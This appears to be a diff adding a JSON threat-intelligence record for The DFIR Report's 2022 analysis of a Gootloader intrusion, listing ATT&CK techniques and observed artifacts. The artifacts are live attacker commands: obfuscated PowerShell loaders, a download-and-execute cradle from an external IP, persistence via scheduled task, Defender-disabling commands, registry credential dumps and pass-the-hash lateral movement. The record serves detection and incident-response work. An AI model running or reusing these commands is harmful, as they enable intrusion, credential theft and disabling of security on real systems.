@@ -1,0 +1,225 @@
+{
+ "id": "2022-05-09-dfir-report-seo-poisoning-a-gootloader-story",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "SEO Poisoning - A Gootloader Story",
+ "url": "https://thedfirreport.com/2022/05/09/seo-poisoning-a-gootloader-story/",
+ "published": "2022-05-09",
+ "summary": "In early February 2022, we witnessed an intrusion employing Gootloader (aka GootKit) as the initial access vector. The intrusion lasted two days and comprised discovery, persistence, lateral movement, collection, defense evasion, credential access and command and control activity. During the post-exploitation phase, the threat actors used RDP, WMI, Mimikatz, Lazagne, WMIExec, and SharpHound. The threat […]",
+ "techniques": [
+  "T1189",
+  "T1204.001",
+  "T1204.002",
+  "T1059.001",
+  "T1053",
+  "T1218.011",
+  "T1555",
+  "T1003.001",
+  "T1087",
+  "T1560",
+  "T1482",
+  "T1615",
+  "T1069",
+  "T1018",
+  "T1033",
+  "T1021.001",
+  "T1021.006",
+  "T1005",
+  "T1039",
+  "T1046",
+  "T1562.001",
+  "T1518.001",
+  "T1071.001",
+  "T1027"
+ ],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKCU:\\SOFTWARE\\Microsoft\\Phone\\Username0",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"powershell.exe\" /c C:\\Windows\\SysWOW64\\WindowsPowerShell\\v1.0\\powershell.exe \"/\"e\" NgAxA\"DQANgA0ADkA\"MgAxADEAOwB\"zAGwAZQBlAHAAIAAtAHMAIAA4AD\"MA\"OwAkAG8AcABqAD0ARwBlAH\"QA\"LQBJAHQ\"AZQBtAFAA\"cg\"B\"vAHAAZQ\"ByA\"HQAeQ\"Ag\"AC0\"AcABh\"AH\"QAaAAg\"ACgAIg\"BoAGsA\"IgArACIAYwB1A\"Do\"AX\"ABz\"AG8\"AZgA\"iACsA\"IgB0AH\"c\"AIgAr\"ACIAY\"QB\"y\"AGUAXABtAGkAYwAiA\"CsAI\"gB\"yAG\"8AcwAiAC\"sA\"IgB\"v\"AG\"YAd\"ABc\"AFAAa\"AB\"vAG4AZQBcACIAKwBbAE\"UAbgB2\"AGkAc\"gBv\"AG4\"A\"bQBlAG4\"AdA\"B\"dADo\"AOgAo\"ACIAdQBzA\"GUAIgArAC\"IAcgBuACIAK\"wAiAGEAb\"QBlACIAKQArA\"C\"IAM\"AAi\"AC\"kAOwB\"mAG8AcgAg\"ACg\"A\"J\"AB1AG8APQAw\"ADs\"AJAB1AG8AIAA\"tAG\"wAZQAgADc\"A\"N\"gA\"wADsA\"JAB1AG8AK\"wArA\"CkAewBUAHIAeQ\"B7A\"CQA\"b\"QBwA\"GQAKw\"A9A\"CQA\"bwB\"wAGo\"ALgA\"kAHU\"AbwB9AEM\"AY\"QB\"0A\"GMAaAB7AH0AfQA7ACQAdQB\"vAD0A\"M\"AA7AHc\"AaAB\"pAGwAZQAo\"ACQAdAByAH\"U\"AZQApA\"H\"sAJAB1AG\"8AKwA\"r\"A\"DsAJABrAG8APQB\"bAG\"0AY\"QB0AGgAX\"QA6ADo\"AK\"AAi\"AH\"MAcQAiACs\"AIgByAHQAI\"g\"ApACgAJ\"AB1A\"G8\"AKQA\"7A\"GkA\"ZgAoACQA\"awBvACA\"ALQB\"lAHEAIAAxADAAM\"A\"AwACkAew\"B\"iAHIA\"Z\"Q\"Bh\"AGsAfQB9A\"CQAeQB\"sAD0AJABtAH\"A\"AZAAuAH\"IAZQBwA\"GwAY\"QB\"jA\"GU\"A\"KAA\"iACMAIgAsACQAawBv\"ACk\"AOwA\"kAGsAagB\"iAD\"0AWwB\"iA\"HkA\"dA\"Bl\"AFsA\"XQBdA\"DoAOgAo\"ACIAb\"gBlACIAKw\"AiA\"HcA\"IgApACgAJAB5AGwA\"L\"gBM\"AG\"UA\"bgBn\"A\"HQAaAAvADIAKQA7\"AGYAbwB\"yACg\"A\"JA\"B\"1A\"G8A\"P\"QAwADsAJAB1AG\"8\"AIAAt\"A\"G\"w\"A\"dAAgA\"CQA\"eQ\"B\"sAC4AT\"ABlAG4AZwB0AG\"gAOwAkAHUAb\"wArAD\"0A\"MgA\"pAH\"s\"AJABrAGoAY\"gBbACQ\"AdQBvAC8AMgBdAD0AWwBjAG8AbgB\"2\"AGUAcgB0A\"F\"0\"A\"OgA\"6\"ACgAIgBU\"AG8AQg\"AiACsA\"IgB5AHQAZ\"Q\"AiACkAKA\"AkAH\"kAbAAuA\"FM\"Ad\"QBiAHMA\"dAB\"yAGkAb\"gBnACgAJAB1AG8\"AL\"AAy\"A\"CkA\"LAAoADIAK\"gA4AC\"kAKQB9AFsA\"cg\"Bl\"AGYAb\"ABlAGM\"AdA\"BpAG8\"AbgAuAGEAcw\"BzAGUAbQBiA\"GwAeQBd\"ADo\"AOgAoAC\"IAT\"ABv\"AC\"IA\"K\"wAiAGEA\"Z\"AA\"i\"AC\"kAKA\"A\"kAGsAagB\"iACkAO\"wBbAE8AcA\"Bl\"AG4AXQA6\"A\"D\"oA\"KAAiAF\"QAZQAiA\"C\"sAIgBzA\"H\"Q\"AIgAp\"A\"Cg\"AKQA7ADYA\"MQA\"xAD\"gAOQA\"4ADUAN\"AA0AD\"sA",
+   "program": "powershell.exe",
+   "truncated": true,
+   "section": "Execution"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "614649211; sleep -s 83; $opj=Get-ItemProperty -path (\"hkcu:\\software\\microsoft\\Phone\\\"+[Environment]::(\"username\")+\"0\"); for ($uo=0;$uo -le 760;$uo++) { Try{$mpd+=$opj.$uo}Catch{} }; $uo=0; while($true) { $uo++;$ko=[math]::(\"sqrt\")($uo); if($ko -eq 1000){break} } $yl=$mpd.replace(\"#\",$ko); $kjb=[byte[]]::(\"new\")($yl.Length/2); for($uo=0;$uo -lt $yl.Length;$uo+=2){ $kjb[$uo/2]=[convert]::(\"ToByte\")($yl.Substring($uo,2),(2*8)) } [reflection.assembly]::(\"Load\")($kjb); [Open]::(\"Test\")(); 6118985",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell.exe -nop -w hidden -c \"IEX ((new-object net.webclient).downloadstring('http://37.120.198.225:80/trio'))\"",
+   "program": "powershell.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Register-ScheduledTask $u -In (New-ScheduledTask -Ac (New-ScheduledTaskAction -E ([Diagnostics.Process]::GetCurrentProcess().MainModule.FileName) -Ar (\"-w h -e \"+$a)) -Tr (New-ScheduledTaskTrigger -AtL -U $u));",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /delete /tn \"\\Microsoft\\Windows\\Windows Defender\\Windows Defender Scheduled Scan\" /f",
+   "program": "schtasks.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /delete /tn \"\\Microsoft\\Windows\\Windows Defender\\Windows Defender Cache Maintenance\" /f",
+   "program": "schtasks.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /delete /tn \"\\Microsoft\\Windows\\Windows Defender\\Windows Defender Cleanup\" /f",
+   "program": "schtasks.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /delete /tn \"\\Microsoft\\Windows\\Windows Defender\\Windows Defender Verification\" /f",
+   "program": "schtasks.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Set-MpPreference -DisableRealtimeMonitoring $true",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Set-MpPreference -DisableArchiveScanning $true",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Set-MpPreference -DisableBehaviorMonitoring $true",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Set-MpPreference -DisableIOAVProtection $true",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Set-MpPreference -DisableIntrusionPreventionSystem $true",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Set-MpPreference -DisableScanningNetworkFiles $true",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Set-MpPreference -MAPSReporting 0",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Set-MpPreference -DisableCatchupFullScan $True",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Set-MpPreference -DisableCatchupQuickScan $True",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -nop -noni -ep bypass -w h -c \"\"$t=([type]'Convert');&([scriptblock]::Create(($t::(($t.GetMethods()|?{$_.Name-clike'F*g'}).Name)('NWYsOV90Zjxec3t0cmUxX3RlP0Z0c1J9eHR/ZTgqNWQsNWY/OTk5OTVmOD9BYl5ze3RyZT9cdGV5fnViOG0uajlYZXR8MUdwY3hwc310K044P0dwfWR0P19wfHQ8cn14enQ2VTt2Nmw4P19wfHQ4P1h/Z356dDk2eWVlYSs+PiAjJj8hPyE/ICskJiYhIj42OCo3OVVYQzFQfXhwYis+WDtJODk1ZDgqMVh8YX5jZTxcfnVkfXQxUitNRGJ0Y2JNaGRieXA/fH5ifXRoTVh/Z356dDxGXFhUaXRyP2FiICoxWH9nfnp0PEZcWFRpdHIxPEVwY3Z0ZTFCWVBDVCAxPFV+fHB4fzFhY354f2JkY3B/cnQ/fX5ycH0xPERidGN/cHx0MVh/YmVwfX10YzE8WXBieTF0IyF0KSByJHIhJ3JydyMpKSUmJXIkKSB3ICIlIyJzKDE8Un58fHB/dTEzYX5mdGNieXR9fT90aXQxX3RmPFhldHxBY35hdGNlaDE8QXBleTE2WVpdXCtNQmhiZXR8TVJkY2N0f2VSfn9lY359QnRlTVJ+f2Vjfn1NXWJwNjE8X3B8dDE2VXhicHN9dEN0YmVjeHJldHVQdXx4fzYxPEdwfWR0MSExPEFjfmF0Y2VoRWhhdDFVRl5DVTMxPGd0Y3N+YnQ=')|%{$_-bxor17}|%{[char]$_})-join''))\"\"",
+   "program": "powershell.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c \"reg.exe save hklm\\sam c:\\users\\REDACTED\\appdata\\local\\temp\\1\\dznuxujzr\"",
+   "program": "cmd.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c \"reg.exe save hklm\\system c:\\users\\REDACTED\\appdata\\local\\temp\\1\\mkffdg\"",
+   "program": "cmd.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c \"reg.exe save hklm\\security c:\\users\\REDACTED\\appdata\\local\\temp\\1\\iszmqwmjemt\"",
+   "program": "cmd.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -nop -exec bypass -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAGMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQAyADcALgAwAC4AMAAuADEAOgAxADAAMAA0ADkALwAnACkAOwAgAEkAbgB2AG8AawBlAC0AQgBsAG8AbwBkAEgAbwB1AG4AZAAgAC0AQwBvAGwAbABlAGMAdABpAG8AbgBNAGUAdABoAG8AZAAgAEEAbABsAA==",
+   "program": "powershell.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "WMIC /Node:localhost /Namespace:\\\\root\\SecurityCenter2 Path AntiVirusProduct Get displayName /Format:List",
+   "program": "wmic.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell.exe ls C:\\ > C:\\file.txt",
+   "program": "powershell.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "psexec \\\\<redacted> -u <redacted>\\<redacted> -p <redacted> reg add \"hklm\\system\\currentcontrolset\\control\\lsa\" /f /v DisableRestrictedAdmin /t REG_DWORD /d 0",
+   "program": "psexec.exe",
+   "truncated": true,
+   "section": "Lateral Movement"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -nop -noni -ep bypass -w h -c \"$u=('http://127.0.0.1:47961/'|%%{(IRM $_)});&(''.SubString.ToString()[67,72,64]-Join'')($u); Import-Module C:\\Users\\<redacted>\\Invoke-WMIExec.ps1; Invoke-WMIExec -Target <redacted> -Domain <redacted> -Username <redacted> -Hash <redacted> -Command \"powershell.exe New-ItemProperty -Path 'HKLM:\\System\\CurrentControlSet\\Control\\Lsa' -Name 'DisableRestrictedAdmin' -Value 0 -PropertyType DWORD\" -verbose\"",
+   "program": "powershell.exe",
+   "truncated": true,
+   "section": "Lateral Movement"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "%windir%\\syswow64\\rundll32.exe",
+   "section": "Cobalt Strike"
+  }
+ ]
+}
